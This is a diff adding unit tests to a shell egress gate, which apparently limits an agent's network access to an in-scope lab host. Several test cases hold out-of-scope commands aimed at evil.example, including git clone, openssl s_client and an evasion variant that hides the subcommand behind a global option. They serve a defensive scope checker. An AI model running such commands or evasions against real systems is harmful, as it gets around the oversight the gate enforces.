@@ -216,6 +216,125 @@ describe("shell egress gate", () => {
     expect(allowed.allowed).toBe(true)
   })
 
+  test("local python heredoc using local database files and filenames is allowed", () => {
+    const denyAll: DestinationChecker = () => ({ ok: false, reason: "deny" })
+    const migration = `python3 - <<'PY'
+import os, psycopg2
+url = os.environ.get("DATABASE_URL")
+conn = psycopg2.connect(url)
+cur = conn.cursor()
+cur.execute("SELECT filename FROM _migrations")
+files = ["runner.py", "manifest.json", "notes.txt"]
+conn.close()
+PY`
+    const sqlite = `python3 - <<'PY'
+import sqlite3
+c = sqlite3.connect("assessments.db")
+rows = c.execute("SELECT name FROM sqlite_master").fetchall()
+print(rows)
+PY`
+    for (const command of [migration, sqlite]) {
+      const decision = checkShellEgress(command, { checkDestination: denyAll })
+      expect(decision.allowed, command).toBe(true)
+      expect(decision.tools, command).toEqual([])
+      expect(analyzeShellCommand(command).isNetwork, command).toBe(false)
+    }
+  })
+
+  test("local python script with sqlite and json output filenames is allowed", () => {
+    const script = [
+      "import sqlite3, json, os",
+      "con = sqlite3.connect(os.path.expanduser('~/.argus/assessments/assessments.db'))",
+      "rows = con.execute('SELECT name FROM sqlite_master').fetchall()",
+      "open('manifest.json', 'w').write(json.dumps(rows))",
+      "open('runner.py', 'w').write('print(1)')",
+    ].join("\n")
+    const denyAll: DestinationChecker = () => ({ ok: false, reason: "deny" })
+    const allowed = checkShellEgress("python3 ./export_session.py", {
+      checkDestination: denyAll,
+      readFile: () => script,
+      cwd: "/tmp/argus",
+    })
+    expect(allowed.allowed).toBe(true)
+    expect(allowed.tools).toEqual([])
+
+    const heredoc = `python3 - <<'PY'\n${script}\nPY`
+    expect(checkShellEgress(heredoc, { checkDestination: denyAll }).allowed).toBe(true)
+  })
+
+  test("remote database DSNs and socket imports are still gated", () => {
+    const dsn = `python3 -c "import psycopg2; psycopg2.connect('postgresql://db.other.example/app')"`
+    const denied = checkShellEgress(dsn, { checkDestination: allowTarget(["lab1.ctfbox.net"]) })
+    expect(denied.allowed).toBe(false)
+    expect(denied.destinations).toContain("postgresql://db.other.example/app")
+
+    const sock = `python3 -c "from socket import socket\ns = socket()\ns.connect((h, 80))"`
+    const unresolved = checkShellEgress(sock, { checkDestination: () => ({ ok: true }) })
+    expect(unresolved.allowed).toBe(false)
+    expect(unresolved.reason).toContain("cannot be verified")
+  })
+
+  test("a quoted local filename is not inferred as a host destination", () => {
+    const decision = checkShellEgress(`curl -s https://lab1.ctfbox.net/api -o "out.json"`, {
+      checkDestination: allowTarget(["lab1.ctfbox.net"]),
+    })
+    expect(decision.allowed).toBe(true)
+    expect(decision.destinations).toEqual(["https://lab1.ctfbox.net/api"])
+  })
+
+  test("local git subcommands are not treated as network commands", () => {
+    const denyAll: DestinationChecker = () => ({ ok: false, reason: "deny" })
+    for (const command of [
+      "git status",
+      "git log --oneline -5",
+      "git add -A",
+      "git commit -m 'msg'",
+      "git diff HEAD",
+      "git branch -a",
+      "git rev-parse HEAD",
+      "git --version",
+      "git -C . status",
+      "git -c user.name=x commit -m y",
+    ]) {
+      const decision = checkShellEgress(command, { checkDestination: denyAll })
+      expect(decision.allowed).toBe(true)
+      expect(decision.tools).toEqual([])
+      expect(analyzeShellCommand(command).isNetwork).toBe(false)
+    }
+  })
+
+  test("network git subcommands are still scope checked", () => {
+    const denied = checkShellEgress("git clone https://evil.example/x.git", {
+      checkDestination: allowTarget(["lab1.ctfbox.net"]),
+    })
+    expect(denied.allowed).toBe(false)
+    expect(denied.destinations).toContain("https://evil.example/x.git")
+
+    const allowed = checkShellEgress("git clone https://lab1.ctfbox.net/x.git", {
+      checkDestination: allowTarget(["*.ctfbox.net"]),
+    })
+    expect(allowed.allowed).toBe(true)
+
+    // A global option value must not hide the subcommand.
+    const hidden = checkShellEgress("git -C repo clone https://evil.example/x.git", {
+      checkDestination: allowTarget(["lab1.ctfbox.net"]),
+    })
+    expect(hidden.allowed).toBe(false)
+    expect(hidden.destinations).toContain("https://evil.example/x.git")
+  })
+
+  test("local openssl subcommands are not treated as network commands", () => {
+    const allowed = checkShellEgress("openssl rand -hex 16", {
+      checkDestination: () => ({ ok: false, reason: "deny" }),
+    })
+    expect(allowed.allowed).toBe(true)
+
+    const denied = checkShellEgress("openssl s_client -connect evil.example:443", {
+      checkDestination: allowTarget(["lab1.ctfbox.net"]),
+    })
+    expect(denied.allowed).toBe(false)
+  })
+
   test("analysis reports the tools and destinations without a verdict", () => {
     const analysis = analyzeShellCommand('curl -X POST https://lab1.ctfbox.net/api/v1/accounts -d "{}"')
     expect(analysis.isNetwork).toBe(true)
